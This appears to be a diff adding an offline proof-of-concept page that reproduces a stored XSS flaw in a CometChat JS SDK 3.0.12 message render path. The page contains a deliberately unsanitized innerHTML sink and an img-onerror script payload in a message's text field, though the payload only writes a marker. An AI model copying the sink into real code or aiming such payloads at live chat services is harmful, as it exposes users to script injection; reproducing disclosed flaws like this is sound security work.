@@ -1,0 +1,115 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8" />
+<title>CVE-2026-39154 local repro</title>
+<style>
+  body { background:#fff; color:#000; font-family: Arial, sans-serif; margin: 24px; }
+  h1 { font-size: 16px; }
+  .note { font-size: 12px; color:#333; background:#f4f4f4; border:1px solid #ccc; padding:10px; max-width:720px; }
+  #messages { border:1px solid #999; max-width:520px; margin-top:16px; padding:8px; min-height:60px; }
+  .msg { border-bottom:1px solid #eee; padding:6px 4px; }
+  .msg .who { font-size:11px; color:#666; }
+  .msg .body { font-size:14px; }
+  #result { margin-top:16px; font-family: monospace; font-size:14px; }
+  #result.fired { color:#b00; font-weight:bold; }
+</style>
+</head>
+<body>
+
+<h1>CVE-2026-39154 - local reproduction of the CometChat JS SDK 3.0.12 render sink</h1>
+
+<div class="note">
+  This is a LOCAL, OFFLINE reproduction using SYNTHETIC data only. No live CometChat
+  service is contacted. The message below is a hand-made stored-message object
+  (payload.json). It is passed to <code>renderMessage()</code>, a faithful local
+  stand-in for the unsanitized SDK 3.0.12 render path that inserts a message's
+  <code>data.text</code> into the DOM without contextual output encoding. Because the
+  field is written via <code>innerHTML</code> rather than as text, HTML markup inside
+  it is parsed and its script runs. The disclosed fixed SDK sanitizes / encodes this
+  field, so the same input would render as inert text. The payload here is a harmless
+  marker: it writes "RESULT: XSS-FIRED" into the page instead of doing anything
+  sensitive.
+</div>
+
+<div id="messages"></div>
+
+<div id="result">RESULT: (waiting - sink has not fired)</div>
+
+<script>
+// -------------------------------------------------------------------------
+// Faithful LOCAL stand-in for the CometChat JS SDK 3.0.12 message render path.
+// This is NOT the vendor's source. It is a minimal reproduction of the single
+// unsanitized DOM sink described in the writeup: the group message's
+// data.text is read and injected into the message list as HTML.
+//
+// A CometChat TextMessage exposes its text as message.data.text (getText()).
+// The vulnerable UI path took that string and set it as element HTML, e.g.:
+//     bubble.innerHTML = message.getText();
+// instead of using textContent / contextual encoding. That is reproduced below.
+// -------------------------------------------------------------------------
+
+function getText(message) {
+  // mirrors CometChat TextMessage#getText(): returns data.text verbatim
+  return message && message.data ? message.data.text : "";
+}
+
+function renderMessage(message) {
+  var list = document.getElementById("messages");
+
+  var row = document.createElement("div");
+  row.className = "msg";
+
+  var who = document.createElement("div");
+  who.className = "who";
+  // sender/type shown as plain text (this part was never the sink)
+  who.textContent = (message.sender && message.sender.uid ? message.sender.uid : "unknown")
+                    + " -> group:" + message.receiver + " [" + message.type + "]";
+  row.appendChild(who);
+
+  var body = document.createElement("div");
+  body.className = "body";
+
+  // *** THE VULNERABLE SINK (SDK 3.0.12 code path reproduced locally) ***
+  // data.text is inserted as HTML with no output encoding.
+  body.innerHTML = getText(message);
+
+  row.appendChild(body);
+  list.appendChild(row);
+}
+
+// Embedded copy of the stored message. This is byte-identical to the data.text
+// field in payload.json. It is rendered synchronously below so the sink fires
+// deterministically during initial page load (this also makes the demo robust
+// under file:// and under headless --screenshot capture, which fires at the
+// load event before an async fetch would resolve).
+var STORED_MESSAGE = {
+  id: "1001",
+  sender: { uid: "attacker", name: "attacker" },
+  receiverType: "group",
+  receiver: "demo-group",
+  category: "message",
+  type: "text",
+  data: { text: "<img src=x onerror=\"window.__xss_fired=true;var r=document.getElementById('result');if(r){r.textContent='RESULT: XSS-FIRED';r.className='fired';}document.title='XSS-FIRED';console.log('XSS-FIRED via data.text onerror');\">" }
+};
+
+// Simulate the client receiving a stored message from group history and handing
+// it to the (vulnerable) renderer. No network to any live service is involved.
+renderMessage(STORED_MESSAGE);
+
+// Also load payload.json (the canonical stored-message artifact) and confirm it
+// parses and carries the same injection field. This does not re-render; it just
+// demonstrates that the on-disk payload.json is a live, loadable copy.
+fetch("payload.json")
+  .then(function (r) { return r.json(); })
+  .then(function (msg) {
+    var same = msg && msg.data && msg.data.text === STORED_MESSAGE.data.text;
+    console.log("payload.json loaded; data.text matches embedded copy:", same);
+  })
+  .catch(function () {
+    console.log("payload.json not fetched (likely file://); embedded copy already rendered.");
+  });
+</script>
+
+</body>
+</html>
